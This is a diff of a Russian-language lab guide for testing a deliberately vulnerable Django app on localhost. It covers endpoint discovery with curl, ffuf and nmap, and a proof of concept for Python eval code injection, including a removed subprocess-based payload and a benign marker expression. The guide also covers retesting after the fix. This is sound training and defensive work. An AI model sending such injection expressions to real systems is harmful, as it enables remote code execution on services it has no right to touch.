@@ -20,13 +20,12 @@
 Через обычный браузер Kali и DevTools → Network пройдите доступные функции, формы, инструменты импорта/поиска и AJAX-операции. Выделите POST endpoints и запишите поля, Content-Type, требуемую роль, ограничения длины и формат ответа. Burp Proxy — необязательная альтернатива. При наличии OWASP ZAP выполните Spider в Context http://127.0.0.1:8001; это необязательная альтернатива ручному обходу. Без ZAP используйте следующий CLI-маршрут discovery (Kali, только loopback):
 
 ```bash
-export LAB_BASE='http://127.0.0.1:8001'
-curl -sS -i "$LAB_BASE/"
-curl -sS "$LAB_BASE/" | grep -Eo '(href|action)="[^"]+"' | sort -u
-curl -sS -i "$LAB_BASE/api/docs/"
-curl -sS "$LAB_BASE/api/v1/openapi.json" | jq -r '.paths | keys[]'
+curl -sS -i "http://127.0.0.1:8001/"
+curl -sS "http://127.0.0.1:8001/" | grep -Eo '(href|action)="[^"]+"' | sort -u
+curl -sS -i "http://127.0.0.1:8001/api/docs/"
+curl -sS "http://127.0.0.1:8001/api/v1/openapi.json" | jq -r '.paths | keys[]'
 test -r /usr/share/seclists/Discovery/Web-Content/common.txt
-ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u "$LAB_BASE/FUZZ" -mc all -fc 404 -rate 5 -t 5
+ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u "http://127.0.0.1:8001/FUZZ" -mc all -fc 404 -rate 5 -t 5
 ```
 
 Команды показывают только опубликованные ссылки/формы, документированные API paths и кандидатов из небольшого словаря. Каждый POST-кандидат подтвердите штатным workflow и отдельным curl -i; не отправляйте PoC на произвольные найденные маршруты. После обнаружения зафиксируйте фактические method, path, поля, Content-Type и роль.
@@ -125,75 +124,36 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage
 
 **Приложения:** E-01 baseline; E-02 безопасный PoC и ответ; E-03 Whitebox call chain; E-04 сведения о контексте процесса и ограничениях контейнера; E-05 diff и retest. Указать дату, SHA-256 и назначение каждого артефакта.
 
-## Приложение A. Разбор команд безопасного PoC
+## Приложение A. Полное CLI-воспроизведение без shell-переменных
 
-curl -sS -i выводит status, headers и body. Найдите фактическое поле ввода через обычный workflow и DevTools → Network (Burp HTTP history — необязательная альтернатива), затем отправляйте только безвредный фиксированный marker, предусмотренный лабораторным тестом. В curl -b передаётся тестовая сессия, -X задаёт метод, --data-urlencode кодирует значение формы. Подтверждение ограничивается результатом marker внутри контейнера. Не исследуйте файловую систему, переменные окружения, сеть, persistence или выход из контейнера. Отдельно проверьте безопасный арифметический ввод и повторите оба теста после исправления.
-
-
-### A.1 Команда контроля формы
-
-    curl -sS -i -b reader.cookies -X POST --data-urlencode 'expression=1+1' http://127.0.0.1:8001/_lab/rce/evaluate/
-
--b передаёт cookie jar тестовой сессии; -X POST задаёт метод; --data-urlencode кодирует значение формы; -sS скрывает progress и оставляет ошибки; -i показывает заголовки. Этот арифметический ввод — baseline для проверки маршрута и авторизации, а не доказательство выполнения команды ОС. Для проверки исполнения используйте только фиксированный безопасный marker, описанный в основном сценарии LAB, и не расширяйте воздействие на файлы, сеть, секреты или хост. После исправления произвольное выражение должно быть отклонено безопасным обработчиком, а штатный функционал — сохранён.
-
-
-### A.2 Точный benign marker запрос
+### A.1 Разведка доступных форм и API
 
 ```bash
-curl -sS -i -b reader.cookies --data-urlencode "expression=__import__('subprocess').run(['printf','LAB-RCE-MANUAL-MARKER'],capture_output=True,text=True).stdout" http://127.0.0.1:8001/_lab/rce/evaluate/
+curl -sS -i http://127.0.0.1:8001/
+curl -sS -i http://127.0.0.1:8001/api/docs/
+curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json
+curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|textarea|input|expression|evaluate'
 ```
 
-Так как передан `--data-urlencode`, curl автоматически использует POST. `-b reader.cookies` прикрепляет аутентифицированную сессию; `expression` — точное имя поля обработчика; `subprocess.run` запускает только `printf` с фиксированной строкой; `capture_output=True` возвращает stdout, `text=True` декодирует его как текст. Ожидается HTTP 200 и JSON `result` со значением `LAB-RCE-MANUAL-MARKER`. Это подтверждает выполнение кода в web-процессе, но не проверяет чтение файлов/секретов, сеть или escape из контейнера. Negative control: `expression=1+1` возвращает `2`, но сам по себе не доказывает RCE.
+Fixture endpoint `/_lab/rce/evaluate/` изолирован в vulnerable URLconf и не обязан иметь ссылку в интерфейсе. В отчёте отделяйте обнаружение реального workflow от проверки заранее известного учебного endpoint.
 
-### A.3 Проверка ошибки и безопасный retest
-
-Для проверки обработки некорректного ввода отправьте пустое значение и значение, превышающее лимит 512 символов. Эти запросы не запускают команду ОС:
+### A.2 Baseline и benign execution marker
 
 ```bash
-curl -sS -i -b reader.cookies --data-urlencode 'expression=' http://127.0.0.1:8001/_lab/rce/evaluate/
-python3 -c 'print("A"*513)' | wc -c
-curl -sS -i -b reader.cookies --data-urlencode "expression=$(python3 -c 'print("1"*513)')" http://127.0.0.1:8001/_lab/rce/evaluate/
+curl -sS -i -b reader.cookies -X POST --data-urlencode 'expression=1+1' http://127.0.0.1:8001/_lab/rce/evaluate/
+curl -sS -i -b reader.cookies -X POST --data-urlencode "expression=__import__('builtins').str('LAB-RCE-CLI-MARKER')" http://127.0.0.1:8001/_lab/rce/evaluate/
+curl -sS -i -b reader.cookies -X POST --data-urlencode 'expression=__import__(invalid)' http://127.0.0.1:8001/_lab/rce/evaluate/
 ```
 
-Первый запрос должен вернуть HTTP 400 из-за пустого expression. Вторая команда показывает размер сформированной строки вместе с переводом строки. Третий передаёт строку длиной 513 символов и также должен вернуть HTTP 400. Не используйте эти проверки как доказательство исправления eval: они подтверждают только валидацию длины.
+Первый запрос — арифметический baseline и должен вернуть result `2`. Второй должен вернуть `LAB-RCE-CLI-MARKER`, подтверждая выполнение произвольного Python expression. Третий — negative control, ожидается HTTP 400. PoC не читает файлы, секреты и environment, не открывает сеть и не создаёт persistence.
 
-Для ретеста после удаления eval выполните из PowerShell на Windows-хосте в checkout исправленного состояния:
+### A.3 Whitebox и retest
 
 ```powershell
-docker compose up -d --build
-docker compose ps
-docker compose exec web python manage.py check
+rg -n "eval\(|insecure_expression_evaluator" transfer config
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabRceTests
+curl.exe -sS -i -b reader.cookies -X POST --data-urlencode "expression=__import__('builtins').str('LAB-RCE-RETEST')" http://127.0.0.1:8000/_lab/rce/evaluate/
 ```
 
-Первый тест должен проверять, что benign expression больше не приводит к исполнению произвольного Python-кода, а разрешённое выражение по-прежнему обрабатывается. Второй — только проверяет доступность Python AST parser и сам по себе не доказывает безопасность. Повторите в Kali тот же запрос A.2 к исправленному deployment: маркер не должен появиться, а обработчик должен вернуть контролируемый отказ (обычно HTTP 400/403). Уязвимая ветка broken намеренно сохраняет sink, поэтому её тестовый результат не является retest исправления. Зафиксируйте SHA исправленного checkout, версию образа и фактический HTTP status.
+Тест на broken подтверждает намеренно уязвимое поведение, а HTTP 404 на порту 8000 — только изоляцию учебного endpoint. После исправления реального пользовательского workflow повторите его безопасный baseline и убедитесь, что ввод трактуется как данные, а не Python expression.
 
-
-**Уточнение о regression tests:** BrokenLabRceTests в ветке broken проверяет намеренно уязвимое выполнение и не должен запускаться как pass-критерий исправления. В исправленном checkout выполните:
-
-```powershell
-docker compose exec web python manage.py check
-```
-
-Затем повторите HTTP-запрос A.2 на исправленном deployment: маркер не должен появиться, ожидается контролируемый отказ. manage.py check проверяет конфигурацию, но не заменяет отдельный patched regression test. Такой тест должен проверять отсутствие marker для A.2 и сохранение разрешённой арифметики.
-
-
-## Приложение B. CLI-разведка обработчика и безопасное подтверждение eval
-
-```bash
-export LAB_HOST='127.0.0.1'
-export LAB_BASE="http://$LAB_HOST:8001"
-nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
-whatweb -a 1 "$LAB_BASE/"
-curl -sS "$LAB_BASE/" -o lab05-index.html
-grep -Ein '<form|method=.post|textarea|input|expression|evaluate' lab05-index.html
-curl -sS -i -b reader.cookies -X POST \
-  --data-urlencode 'expression=1+1' \
-  "$LAB_BASE/_lab/rce/evaluate/"
-curl -sS -i -b reader.cookies -X POST \
-  --data-urlencode "expression=__import__('subprocess').run(['printf','LAB-RCE-CLI-MARKER'],capture_output=True,text=True).stdout" \
-  "$LAB_BASE/_lab/rce/evaluate/"
-```
-
-Nmap/WhatWeb выполняют ограниченный fingerprint. `grep` ищет формы и возможные поля на главной странице; фактический workflow и POST-параметр подтвердите через DevTools → Network, не отправляйте payload произвольным URL. Первый POST — арифметический baseline. Второй передаёт единственный безвредный marker через Python expression; `--data-urlencode` кодирует кавычки и скобки. Для уязвимого fixture ожидается HTTP 200 с `LAB-RCE-CLI-MARKER` внутри JSON result.
-
-Это подтверждает выполнение выражения в тестовом процессе, но не разрешает чтение файлов, переменных окружения, сетевые действия, persistence или выход из контейнера. Сохраните request/response без cookie. Retest: произвольное выражение с вызовом Python API отклоняется, marker отсутствует, штатная операция сохраняется.
